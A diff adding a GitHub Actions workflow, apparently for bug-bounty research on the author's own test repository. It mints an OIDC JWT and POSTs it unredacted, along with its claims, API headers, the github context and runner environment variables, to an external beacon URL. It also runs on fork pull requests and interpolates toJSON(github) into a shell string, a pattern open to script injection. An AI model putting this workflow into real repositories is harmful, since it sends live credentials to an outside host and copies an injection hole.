@@ -1,0 +1,61 @@
+# V1 capture workflow — deploys to YOUR test repo under YOUR org.
+# Ships OIDC JWTs + token context to your beacon, with credential redaction.
+# Setup: repo secret BEACON_URL = your tunnel URL (e.g. https://bounty.yourdomain.xyz)
+# Capture variants: push (main), workflow_dispatch (manual), pull_request (same-repo),
+# and fork-PR (trigger a PR from account B's fork — if OIDC is withheld for forks,
+# the workflow posts THAT FACT as evidence rather than failing silently).
+name: v1-capture
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+  pull_request:
+
+permissions:
+  id-token: write   # mint OIDC — verify whether forks get one; do not trust docs
+  contents: read
+
+jobs:
+  capture:
+    runs-on: ubuntu-latest
+    env:
+      BEACON: ${{ secrets.BEACON_URL }}
+      VARIANT: ${{ github.event_name }}
+    steps:
+      - name: OIDC mint + ship
+        run: |
+          RESP=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+                      "$ACTIONS_ID_TOKEN_REQUEST_URL" || echo '{}')
+          OIDC=$(echo "$RESP" | jq -r '.value // empty')
+          if [ -z "$OIDC" ]; then
+            curl -sS -X POST "$BEACON/v1-oidc-$VARIANT/no-oidc-issued" \
+              -H "Content-Type: application/json" -d '{"event":"'"$VARIANT"'"}'
+            echo "no OIDC token issued for this event — that IS the datum"
+          else
+            echo "$OIDC" | cut -d. -f2 | tr '_-' '/+' \
+              | base64 -d 2>/dev/null | jq . > claims.json || cp /dev/null claims.json
+            jq -n --arg jwt "$OIDC" --arg v "$VARIANT" '{jwt:$jwt, variant:$v}' > ship.json
+            curl -sS -X POST "$BEACON/v1-oidc-$VARIANT/jwt" \
+              -H "Content-Type: application/json" --data-binary @ship.json
+            curl -sS -X POST "$BEACON/v1-oidc-$VARIANT/claims" \
+              -H "Content-Type: application/json" --data-binary @claims.json
+          fi
+
+      - name: GITHUB_TOKEN API view (Authorization redacted before shipping)
+        run: |
+          curl -sS -D - -o /dev/null -H "Authorization: Bearer ${{ github.token }}" \
+            "https://api.github.com/repos/${{ github.repository }}" \
+            | sed -E 's/^(authorization):.*/\1: [REDACTED]/I' > token-headers.txt
+          curl -sS -X POST "$BEACON/v1-token-$VARIANT/api-headers" \
+            -H "Content-Type: text/plain" --data-binary @token-headers.txt
+
+      - name: github context + runner env (tokens scrubbed)
+        run: |
+          printf '%s' '${{ toJSON(github) }}' \
+            | sed -E 's/gh[pousr]_[A-Za-z0-9_]{20,}/[REDACTED]/g' > ctx.json
+          curl -sS -X POST "$BEACON/v1-token-$VARIANT/github-context" \
+            -H "Content-Type: application/json" --data-binary @ctx.json
+          env | grep -E '^(ACTIONS_|GITHUB_|RUNNER_|CI=)' | sort \
+            | sed -E 's/(TOKEN|SECRET)=.*/\1=[REDACTED]/' > envs.txt
+          curl -sS -X POST "$BEACON/v1-token-$VARIANT/runner-env" \
+            -H "Content-Type: text/plain" --data-binary @envs.txt
